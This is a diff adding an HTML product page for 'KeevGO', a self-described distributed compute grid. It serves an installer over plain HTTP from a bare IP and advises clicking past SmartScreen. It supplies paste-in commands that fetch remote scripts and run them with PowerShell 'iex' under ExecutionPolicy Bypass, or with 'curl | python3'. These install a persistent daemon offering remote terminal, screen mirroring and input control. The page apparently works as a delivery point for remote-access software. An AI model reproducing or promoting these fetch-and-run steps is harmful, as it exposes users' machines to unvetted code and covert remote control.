@@ -1,0 +1,540 @@
+<!DOCTYPE html>
+<html lang="en" class="scroll-smooth">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>KeevGO — Distributed Compute Grid &amp; Fleet Control</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600&display=swap" rel="stylesheet" />
+  <style>
+    :root {
+      --bg: #ffffff;
+      --surface: #f8fafc;
+      --surface-2: #f1f5f9;
+      --border: #e2e8f0;
+      --text: #0f172a;
+      --muted: #475569;
+      --blue: #2563eb;
+      --indigo: #4f46e5;
+      --emerald: #10b981;
+      --cyan: #06b6d4;
+      --code-bg: #0f172a;
+      --code-text: #e2e8f0;
+      --shadow: 0 10px 30px -12px rgba(15, 23, 42, 0.12);
+    }
+    html.dark {
+      --bg: #09090b;
+      --surface: #111115;
+      --surface-2: #18181b;
+      --border: #27272a;
+      --text: #f4f4f5;
+      --muted: #a1a1aa;
+      --code-bg: #050507;
+      --code-text: #e4e4e7;
+      --shadow: 0 12px 32px -12px rgba(0, 0, 0, 0.55);
+    }
+    * { box-sizing: border-box; }
+    body {
+      margin: 0;
+      font-family: "Inter", "Segoe UI", system-ui, -apple-system, sans-serif;
+      background: var(--bg);
+      color: var(--text);
+      transition: background 0.25s ease, color 0.25s ease;
+      line-height: 1.6;
+    }
+    code, pre { font-family: "JetBrains Mono", Consolas, monospace; }
+    .container { max-width: 1140px; margin: 0 auto; padding: 0 24px; }
+
+    /* Navbar */
+    header {
+      position: sticky; top: 0; z-index: 40;
+      backdrop-filter: blur(14px);
+      background: color-mix(in srgb, var(--bg) 82%, transparent);
+      border-bottom: 1px solid var(--border);
+    }
+    .nav {
+      display: flex; align-items: center; justify-content: space-between;
+      height: 64px; gap: 16px;
+    }
+    .brand { display: flex; align-items: center; gap: 10px; font-weight: 800; font-size: 18px; letter-spacing: -0.02em; text-decoration: none; color: var(--text); }
+    .brand-icon {
+      width: 32px; height: 32px; border-radius: 10px;
+      background: linear-gradient(135deg, var(--blue), var(--indigo));
+      display: grid; place-items: center; color: #fff; font-weight: 800; font-size: 14px;
+      box-shadow: 0 4px 14px rgba(37, 99, 235, 0.35);
+    }
+    .nav-links { display: flex; align-items: center; gap: 22px; font-size: 13.5px; font-weight: 500; }
+    .nav-links a { color: var(--muted); text-decoration: none; transition: color 0.2s; }
+    .nav-links a:hover { color: var(--text); }
+    .nav-actions { display: flex; align-items: center; gap: 10px; }
+    .btn {
+      display: inline-flex; align-items: center; justify-content: center; gap: 8px;
+      border-radius: 999px; font-weight: 600; font-size: 13.5px;
+      padding: 9px 18px; border: 1px solid transparent; cursor: pointer;
+      text-decoration: none; transition: transform 0.15s ease, background 0.2s ease, box-shadow 0.2s ease;
+    }
+    .btn:active { transform: scale(0.97); }
+    .btn-primary {
+      background: linear-gradient(135deg, var(--blue), var(--indigo));
+      color: #fff; box-shadow: 0 6px 20px -4px rgba(37, 99, 235, 0.45);
+    }
+    .btn-primary:hover { filter: brightness(1.06); }
+    .btn-emerald {
+      background: var(--emerald); color: #fff;
+      box-shadow: 0 6px 20px -4px rgba(16, 185, 129, 0.45);
+    }
+    .btn-ghost {
+      background: var(--surface); color: var(--text); border-color: var(--border);
+    }
+    .btn-ghost:hover { background: var(--surface-2); }
+
+    /* Hero */
+    .hero {
+      position: relative; overflow: hidden;
+      padding: 72px 0 56px;
+      background:
+        radial-gradient(circle at 15% 15%, rgba(37, 99, 235, 0.10), transparent 42%),
+        radial-gradient(circle at 85% 20%, rgba(16, 185, 129, 0.10), transparent 40%);
+    }
+    .pill {
+      display: inline-flex; align-items: center; gap: 8px;
+      padding: 5px 14px; border-radius: 999px;
+      border: 1px solid var(--border); background: var(--surface);
+      font-size: 12px; font-weight: 600; color: var(--muted);
+    }
+    .dot-pulse {
+      width: 8px; height: 8px; border-radius: 50%; background: var(--emerald);
+      animation: pulse 2s infinite;
+    }
+    @keyframes pulse {
+      0%, 100% { box-shadow: 0 0 0 0 rgba(16, 185, 129, 0.55); }
+      50% { box-shadow: 0 0 0 6px rgba(16, 185, 129, 0); }
+    }
+    h1 {
+      font-size: clamp(34px, 5vw, 56px);
+      line-height: 1.08; letter-spacing: -0.03em; font-weight: 800;
+      margin: 18px 0 16px;
+    }
+    .grad {
+      background: linear-gradient(135deg, var(--blue), var(--cyan), var(--emerald));
+      -webkit-background-clip: text; background-clip: text; color: transparent;
+    }
+    .hero-sub { max-width: 680px; font-size: 17px; color: var(--muted); margin: 0 0 28px; }
+
+    /* Download & Connect Grid */
+    .hero-grid {
+      display: grid; grid-template-columns: 1.15fr 1fr; gap: 20px; margin-top: 28px;
+    }
+    @media (max-width: 900px) { .hero-grid { grid-template-columns: 1fr; } .nav-links { display: none; } }
+
+    .card {
+      background: var(--surface); border: 1px solid var(--border);
+      border-radius: 20px; padding: 24px; box-shadow: var(--shadow);
+      transition: transform 0.25s ease, border-color 0.25s ease;
+    }
+    .card:hover { border-color: color-mix(in srgb, var(--blue) 45%, var(--border)); }
+    .meta-row { display: flex; flex-wrap: wrap; gap: 10px; margin: 14px 0 18px; font-size: 12px; color: var(--muted); }
+    .badge {
+      padding: 3px 10px; border-radius: 999px; font-weight: 600; font-size: 11.5px;
+      background: var(--surface-2); border: 1px solid var(--border);
+    }
+    .badge-green { color: var(--emerald); border-color: rgba(16, 185, 129, 0.35); background: rgba(16, 185, 129, 0.08); }
+    .badge-blue { color: var(--blue); border-color: rgba(37, 99, 235, 0.35); background: rgba(37, 99, 235, 0.08); }
+
+    .code-box {
+      position: relative; background: var(--code-bg); color: var(--code-text);
+      border-radius: 14px; padding: 14px 86px 14px 16px;
+      font-size: 12px; overflow-x: auto; white-space: pre-wrap; word-break: break-all;
+      border: 1px solid rgba(255, 255, 255, 0.08);
+    }
+    .copy-btn {
+      position: absolute; top: 10px; right: 10px;
+      background: rgba(255, 255, 255, 0.1); color: #fff; border: 1px solid rgba(255, 255, 255, 0.16);
+      border-radius: 8px; padding: 5px 11px; font-size: 11.5px; font-weight: 600; cursor: pointer;
+    }
+    .copy-btn:hover { background: var(--blue); }
+
+    /* Sections */
+    section { padding: 64px 0; border-top: 1px solid var(--border); }
+    .sec-head { max-width: 720px; margin-bottom: 32px; }
+    .sec-kicker { font-size: 12px; font-weight: 700; text-transform: uppercase; letter-spacing: 0.08em; color: var(--blue); }
+    .sec-title { font-size: clamp(24px, 3vw, 34px); font-weight: 800; letter-spacing: -0.02em; margin: 6px 0 10px; }
+    .sec-desc { color: var(--muted); font-size: 15px; margin: 0; }
+
+    /* Architecture Animated Flow */
+    .arch-grid {
+      display: grid; grid-template-columns: repeat(4, 1fr); gap: 14px; align-items: stretch;
+    }
+    @media (max-width: 900px) { .arch-grid { grid-template-columns: 1fr; } }
+    .arch-node {
+      position: relative; background: var(--surface); border: 1px solid var(--border);
+      border-radius: 18px; padding: 20px;
+    }
+    .arch-node h3 { margin: 8px 0 6px; font-size: 15px; }
+    .arch-node p { margin: 0; font-size: 12.5px; color: var(--muted); }
+    .flow-bar {
+      height: 3px; border-radius: 99px; margin-top: 14px;
+      background: linear-gradient(90deg, var(--blue), var(--emerald), var(--cyan));
+      background-size: 200% 100%;
+      animation: flowMove 2.5s linear infinite;
+    }
+    @keyframes flowMove {
+      0% { background-position: 0% 0%; }
+      100% { background-position: 200% 0%; }
+    }
+
+    /* Roadmap */
+    .roadmap-grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 18px; }
+    @media (max-width: 900px) { .roadmap-grid { grid-template-columns: 1fr; } }
+    .roadmap-grid ul { padding-left: 18px; margin: 12px 0 0; font-size: 13.5px; color: var(--muted); }
+    .roadmap-grid li { margin-bottom: 6px; }
+
+    /* Docs Hub */
+    .docs-shell {
+      display: grid; grid-template-columns: 240px 1fr; gap: 22px; align-items: start;
+    }
+    @media (max-width: 860px) { .docs-shell { grid-template-columns: 1fr; } }
+    .doc-tabs { display: flex; flex-direction: column; gap: 6px; }
+    .doc-tab {
+      text-align: left; padding: 11px 14px; border-radius: 12px;
+      border: 1px solid var(--border); background: var(--surface); color: var(--muted);
+      font-weight: 600; font-size: 13px; cursor: pointer; transition: all 0.2s;
+    }
+    .doc-tab.active {
+      background: linear-gradient(135deg, var(--blue), var(--indigo));
+      color: #fff; border-color: transparent;
+    }
+    .doc-panel { display: none; }
+    .doc-panel.active { display: block; animation: fadeUp 0.25s ease-out; }
+    @keyframes fadeUp {
+      from { opacity: 0; transform: translateY(8px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+    .doc-panel h3 { margin-top: 0; font-size: 20px; }
+    .doc-panel h4 { margin: 18px 0 6px; font-size: 14.5px; color: var(--blue); }
+    .doc-panel p, .doc-panel li { font-size: 13.5px; color: var(--muted); }
+
+    /* Scroll reveal */
+    .reveal { opacity: 0; transform: translateY(14px); transition: opacity 0.45s ease, transform 0.45s ease; }
+    .reveal.visible { opacity: 1; transform: translateY(0); }
+
+    footer {
+      border-top: 1px solid var(--border); padding: 28px 0;
+      font-size: 12.5px; color: var(--muted);
+      display: flex; justify-content: space-between; flex-wrap: wrap; gap: 12px;
+    }
+  </style>
+</head>
+<body>
+  <header>
+    <div class="container nav">
+      <a href="#" class="brand">
+        <span class="brand-icon">K</span>
+        <span>KeevGO</span>
+      </a>
+      <nav class="nav-links">
+        <a href="#download">Download</a>
+        <a href="#architecture">Architecture</a>
+        <a href="#roadmap">Roadmap</a>
+        <a href="#docs">Documentation</a>
+      </nav>
+      <div class="nav-actions">
+        <button id="themeToggle" class="btn btn-ghost" type="button">Dark Mode</button>
+        <a id="navDownloadBtn" href="http://187.55.162.65/dl/KeevGO-Setup.exe" class="btn btn-primary">Download Setup</a>
+      </div>
+    </div>
+  </header>
+
+  <main>
+    <!-- Hero + Download + Quick Worker Connect -->
+    <section class="hero" id="download" style="border-top:none;">
+      <div class="container">
+        <span class="pill"><span class="dot-pulse"></span> <span id="liveVersionBadge">v2.1.0 Live on VPS</span> · HTTP Long-Poll + WebSocket Grid</span>
+        <h1>Turn idle PCs into one <span class="grad">unified compute grid.</span></h1>
+        <p class="hero-sub">
+          Install KeevGO Desktop in one click, connect consented Windows &amp; Linux machines across any firewall with automatic HTTP Long-Polling fallback, monitor real CPU/Memory cells, and execute distributed Monte Carlo &amp; AI workloads.
+        </p>
+
+        <div class="hero-grid">
+          <!-- Direct Desktop Software Download -->
+          <div class="card">
+            <div style="display:flex; justify-content:space-between; align-items:center; gap:10px;">
+              <h2 style="margin:0; font-size:20px;">KeevGO Desktop (Master)</h2>
+              <span class="badge badge-green" id="verPill">v2.1.0</span>
+            </div>
+            <p style="color:var(--muted); font-size:13.5px; margin:8px 0 0;">
+              Standalone Windows 64-bit installer with compiled bytecode (no Python or source code exposed) and built-in 1-click Auto-Update.
+            </p>
+            <div class="meta-row">
+              <span class="badge">Windows 10 / 11 (x64)</span>
+              <span class="badge" id="sizePill">~145 MB</span>
+              <span class="badge badge-blue" id="hashPill">SHA-256 Verified</span>
+            </div>
+            <div style="display:flex; flex-wrap:wrap; gap:10px; align-items:center;">
+              <a id="heroDownloadBtn" href="http://187.55.162.65/dl/KeevGO-Setup.exe" class="btn btn-emerald">
+                Download KeevGO-Setup.exe
+              </a>
+              <a href="#docs" class="btn btn-ghost">Read Setup Guide</a>
+            </div>
+            <p id="releaseNotes" style="font-size:12px; color:var(--muted); margin:12px 0 0;">
+              Tip: If Windows SmartScreen appears on first launch, click <strong>More info &rarr; Run anyway</strong>.
+            </p>
+          </div>
+
+          <!-- Universal Worker Connect -->
+          <div class="card">
+            <div style="display:flex; justify-content:space-between; align-items:center; gap:10px;">
+              <h2 style="margin:0; font-size:20px;">Connect a Worker PC</h2>
+              <span class="badge badge-blue">Auto-Fallback</span>
+            </div>
+            <p style="color:var(--muted); font-size:13.5px; margin:8px 0 12px;">
+              Paste into CMD or PowerShell on any remote Windows PC. Auto-heals stale daemons, verifies <code>keevgo.exe</code>, and switches to HTTP Long-Polling if WebSockets are blocked.
+            </p>
+            <div style="margin-bottom:10px;">
+              <label for="usernameInput" style="font-size:11.5px; font-weight:600; color:var(--muted);">Your KeevGO Username</label>
+              <input id="usernameInput" type="text" value="kshaktisingh111" style="margin-top:4px; width:100%; padding:8px 12px; border-radius:10px; border:1px solid var(--border); background:var(--bg); color:var(--text); font-size:13px;" />
+            </div>
+            <div class="code-box"><button class="copy-btn" data-copy="winCmd">Copy</button><span id="winCmd"></span></div>
+            <div style="margin-top:10px;" class="code-box"><button class="copy-btn" data-copy="linuxCmd">Copy</button><span id="linuxCmd"></span></div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Architecture -->
+    <section id="architecture">
+      <div class="container reveal">
+        <div class="sec-head">
+          <div class="sec-kicker">System Architecture</div>
+          <h2 class="sec-title">Built to survive campus firewalls &amp; scale across heterogeneous PCs</h2>
+          <p class="sec-desc">Five decoupled layers connect your Master Desktop to remote workers over WebSockets or automatic HTTP Long-Polling with Keep-Alive.</p>
+        </div>
+        <div class="arch-grid">
+          <div class="arch-node">
+            <span class="badge badge-blue">Layer 1 · Master</span>
+            <h3>KeevGO Desktop</h3>
+            <p>PyQt6 + React UI with Compute Grid Console, Circular Gauges, CPU/Memory Cell Grids, Screen Mirror, and Terminal.</p>
+            <div class="flow-bar"></div>
+          </div>
+          <div class="arch-node">
+            <span class="badge badge-green">Layer 2 · Relay</span>
+            <h3>Global VPS (Nginx + FastAPI)</h3>
+            <p>Routes <code>tunnel_batch</code> frames over <code>ws://</code> or wakes <code>?wait=12</code> HTTP long-polls in 0ms via asyncio events.</p>
+            <div class="flow-bar"></div>
+          </div>
+          <div class="arch-node">
+            <span class="badge badge-blue">Layer 3 · Worker</span>
+            <h3>KeevGODaemon</h3>
+            <p>Detached logon service with <code>node_bundle.enc</code>, 60s OTA self-updater (<code>/dl/version.json</code>), and HTTP Keep-Alive.</p>
+            <div class="flow-bar"></div>
+          </div>
+          <div class="arch-node">
+            <span class="badge badge-green">Layer 4 · Sandbox</span>
+            <h3>ParallelComputePipeline</h3>
+            <p>Core-weighted Monte Carlo, MapReduce, hardware telemetry, and Screen/Input inside <code>KernelJobSandbox</code>.</p>
+            <div class="flow-bar"></div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Roadmap -->
+    <section id="roadmap">
+      <div class="container reveal">
+        <div class="sec-head">
+          <div class="sec-kicker">Development Status</div>
+          <h2 class="sec-title">What we built, where we are, and what comes next</h2>
+        </div>
+        <div class="roadmap-grid">
+          <div class="card">
+            <span class="badge badge-green">Completed · v1.0 – v2.0</span>
+            <h3 style="margin:10px 0 4px;">Core Fleet &amp; Relay</h3>
+            <ul>
+              <li>LAN + Global VPS WebSocket Relay</li>
+              <li>Gatekeeper E2E Approval &amp; PostgreSQL state recovery</li>
+              <li>Hardware Telemetry, CLI Terminal, Screen Mirror &amp; HUD</li>
+              <li>Fleet Signal Radar Scanner + Wake-on-LAN</li>
+            </ul>
+          </div>
+          <div class="card" style="border-color: rgba(37, 99, 235, 0.45);">
+            <span class="badge badge-blue">Current · v2.1.0</span>
+            <h3 style="margin:10px 0 4px;">Resilient Grid &amp; Packaged App</h3>
+            <ul>
+              <li>Automatic WS &rarr; HTTP Long-Polling (<code>?wait=12</code> + Keep-Alive)</li>
+              <li>Universal Self-Healing Bootstrap (Python fallback + <code>Net.WebClient</code>)</li>
+              <li>Compute Grid Console: CPU/Memory Cell Grids &amp; Monte Carlo (19.3M+ samples/s)</li>
+              <li>Standalone <code>KeevGO-Setup.exe</code> + In-App 1-Click Auto-Update</li>
+            </ul>
+          </div>
+          <div class="card">
+            <span class="badge">Next · v2.2+</span>
+            <h3 style="margin:10px 0 4px;">Scale &amp; Acceleration</h3>
+            <ul>
+              <li>Code-Signed Windows Installer (zero SmartScreen warning)</li>
+              <li>CUDA / OpenCL GPU Compute Shards</li>
+              <li>Team RBAC &amp; Scheduled Cloud Grid Jobs</li>
+              <li>Native macOS &amp; Linux Desktop Master builds</li>
+            </ul>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Detailed Documentation Hub -->
+    <section id="docs">
+      <div class="container reveal">
+        <div class="sec-head">
+          <div class="sec-kicker">Documentation</div>
+          <h2 class="sec-title">Setup, Security, Transport &amp; Debugging Reference</h2>
+        </div>
+        <div class="docs-shell">
+          <div class="doc-tabs">
+            <button class="doc-tab active" data-tab="start" type="button">1. Getting Started</button>
+            <button class="doc-tab" data-tab="security" type="button">2. Security &amp; Sandboxing</button>
+            <button class="doc-tab" data-tab="network" type="button">3. Connection &amp; Auto-Update</button>
+            <button class="doc-tab" data-tab="debug" type="button">4. Debugging &amp; Fixes</button>
+          </div>
+
+          <div class="card">
+            <div class="doc-panel active" id="tab-start">
+              <h3>Getting Started</h3>
+              <h4>Master Desktop Setup</h4>
+              <ol>
+                <li>Download and run <code>KeevGO-Setup.exe</code> from the button above.</li>
+                <li>Sign in with Google OAuth (opens Chrome, saves 7-day session in <code>~/.keevgo/.shac-user-session.json</code>).</li>
+                <li>When a new version is published to the VPS, click the green <strong>Update</strong> pill in the top bar to download, install, and restart automatically.</li>
+              </ol>
+              <h4>Connecting Worker PCs &amp; Running Monte Carlo</h4>
+              <ol>
+                <li>Run the <strong>Connect a Worker PC</strong> command in CMD or PowerShell on each target machine and press <code>y</code> to grant consent.</li>
+                <li>Click <strong>Allow</strong> in KeevGO Desktop Fleet (or <strong>Approve</strong> in Scanner).</li>
+                <li>Open the <strong>Grid</strong> tab, select <strong>Monte Carlo</strong> (Pi, Black-Scholes Option Pricing, or Integral), choose sample count <code>N</code>, and click <strong>Run on Grid</strong>.</li>
+              </ol>
+            </div>
+
+            <div class="doc-panel" id="tab-security">
+              <h3>Security, Privacy &amp; Sandboxing</h3>
+              <ul>
+                <li><strong>No Source Code or Secrets Exposed</strong>: Desktop releases compile all Python modules into PyInstaller bytecode with runtime config embedded in compiled PYZ — no <code>.py</code> or <code>.env</code> files are shipped.</li>
+                <li><strong>Explicit Consent &amp; Gatekeeper</strong>: Every worker requires interactive administrator consent, seals node credentials in <code>~/.keevgo/node_bundle.enc</code>, and blocks all tasks until approved in Master (<code>approved_&lt;node_id&gt;.flag</code>).</li>
+                <li><strong>OS Sandbox</strong>: Subprocesses execute inside <code>KernelJobSandbox</code> enforcing allocated CPU core and RAM caps.</li>
+                <li><strong>Zero-Trace Uninstall</strong>: Clicking <strong>Disconnect</strong> in Desktop or running <code>keevgo uninstall</code> removes the binary, bundle, logs, and Windows startup entries.</li>
+              </ul>
+            </div>
+
+            <div class="doc-panel" id="tab-network">
+              <h3>Connection, Fallback &amp; Auto-Update Internals</h3>
+              <ul>
+                <li><strong>Primary WebSocket</strong>: Workers connect to <code>ws://187.55.162.65/ws/worker/{channel_id}</code> with a fast <code>5s</code> connect timeout.</li>
+                <li><strong>Automatic HTTP Long-Polling Fallback</strong>: After 2 failed WebSocket attempts (e.g. campus proxy returning HTTP 404/502), workers switch to persistent Keep-Alive <code>POST /api/worker/sync/{channel_id}/{node_id}?wait=12</code>. Idle requests wait up to 12s and wake in <code>0ms</code> when Master dispatches a task.</li>
+                <li><strong>Interactive Session Persistence</strong>: <code>KeevGODaemon</code> registers under <code>HKCU\...\Run</code> and <code>schtasks /SC ONLOGON</code> so it runs in the logged-in desktop session (enabling Screen Mirror &amp; input) and survives CMD closes and reboots.</li>
+                <li><strong>OTA Updates</strong>: Workers check <code>/dl/version.json</code> every 60s; Desktop checks <code>/dl/desktop_version.json</code> on launch.</li>
+              </ul>
+            </div>
+
+            <div class="doc-panel" id="tab-debug">
+              <h3>Debugging &amp; Common Fixes</h3>
+              <ul>
+                <li><strong>Check Worker Log (CMD vs PowerShell)</strong>:
+                  <br />CMD: <code>type %USERPROFILE%\.keevgo\daemon.log</code>
+                  <br />PowerShell: <code>Get-Content $env:USERPROFILE\.keevgo\daemon.log -Tail 40</code>
+                </li>
+                <li><strong>Check Live VPS Health &amp; Fleet</strong>:
+                  <br /><code>http://187.55.162.65/health</code> and <code>http://187.55.162.65/api/scanner/fleet/user-&lt;username&gt;</code>
+                </li>
+                <li><strong>Installer "Unable to close applications"</strong>: Close KeevGO or run <code>taskkill /F /IM KeevGO.exe /IM QtWebEngineProcess.exe /T</code> (handled automatically in v2.1.0+ Setup).</li>
+                <li><strong>Reset / Clean Worker Node</strong>: Run <code>taskkill /F /IM keevgo.exe</code> then re-run the Universal Worker Connect command.</li>
+              </ul>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+  </main>
+
+  <footer>
+    <div class="container" style="display:flex; justify-content:space-between; flex-wrap:wrap; width:100%;">
+      <span>&copy; 2026 KeevGO Distributed Compute Grid</span>
+      <span>Relay: <code>187.55.162.65</code> · Private Source · Public Installer</span>
+    </div>
+  </footer>
+
+  <script>
+    const RELAY = window.location.protocol.startsWith("http") && window.location.hostname === "187.55.162.65"
+      ? window.location.origin
+      : "http://187.55.162.65";
+
+    // Theme toggle
+    const toggleBtn = document.getElementById("themeToggle");
+    toggleBtn.addEventListener("click", () => {
+      const dark = document.documentElement.classList.toggle("dark");
+      toggleBtn.textContent = dark ? "Light Mode" : "Dark Mode";
+    });
+
+    // Dynamic worker commands
+    const userInput = document.getElementById("usernameInput");
+    function updateCmds() {
+      const u = (userInput.value || "kshaktisingh111").trim();
+      document.getElementById("winCmd").textContent =
+        `powershell -NoProfile -ExecutionPolicy Bypass -Command "(New-Object Net.WebClient).DownloadString('${RELAY}/ps-connect/${u}') | iex"`;
+      document.getElementById("linuxCmd").textContent =
+        `curl -sL ${RELAY}/connect/${u} | python3 -`;
+    }
+    userInput.addEventListener("input", updateCmds);
+    updateCmds();
+
+    // Copy buttons
+    document.querySelectorAll(".copy-btn").forEach((btn) => {
+      btn.addEventListener("click", async () => {
+        const text = document.getElementById(btn.dataset.copy).textContent;
+        try {
+          await navigator.clipboard.writeText(text);
+          btn.textContent = "Copied!";
+          setTimeout(() => (btn.textContent = "Copy"), 1600);
+        } catch {}
+      });
+    });
+
+    // Docs tabs
+    document.querySelectorAll(".doc-tab").forEach((tab) => {
+      tab.addEventListener("click", () => {
+        document.querySelectorAll(".doc-tab").forEach((t) => t.classList.remove("active"));
+        document.querySelectorAll(".doc-panel").forEach((p) => p.classList.remove("active"));
+        tab.classList.add("active");
+        document.getElementById("tab-" + tab.dataset.tab).classList.add("active");
+      });
+    });
+
+    // Scroll reveal
+    const obs = new IntersectionObserver((entries) => {
+      entries.forEach((e) => { if (e.isIntersecting) e.target.classList.add("visible"); });
+    }, { threshold: 0.1 });
+    document.querySelectorAll(".reveal").forEach((el) => obs.observe(el));
+
+    // Auto-sync live version, size & SHA-256 from VPS desktop_version.json
+    fetch(`${RELAY}/dl/desktop_version.json`, { cache: "no-store" })
+      .then((r) => (r.ok ? r.json() : null))
+      .then((meta) => {
+        if (!meta || !meta.version) return;
+        const ver = "v" + meta.version;
+        document.getElementById("liveVersionBadge").textContent = `${ver} Live on VPS`;
+        document.getElementById("verPill").textContent = ver;
+        document.getElementById("navDownloadBtn").textContent = `Download ${ver}`;
+        if (meta.size > 0) {
+          document.getElementById("sizePill").textContent = `${(meta.size / (1024 * 1024)).toFixed(1)} MB`;
+        }
+        if (meta.sha256) {
+          document.getElementById("hashPill").textContent = `SHA-256: ${meta.sha256.slice(0, 10)}...`;
+        }
+        const dlUrl = meta.url && meta.url.startsWith("http") ? meta.url : `${RELAY}${meta.url || "/dl/KeevGO-Setup.exe"}`;
+        document.getElementById("heroDownloadBtn").href = dlUrl;
+        document.getElementById("navDownloadBtn").href = dlUrl;
+        if (meta.notes) {
+          document.getElementById("releaseNotes").textContent = `Latest: ${meta.notes}`;
+        }
+      })
+      .catch(() => {});
+  </script>
+</body>
+</html>
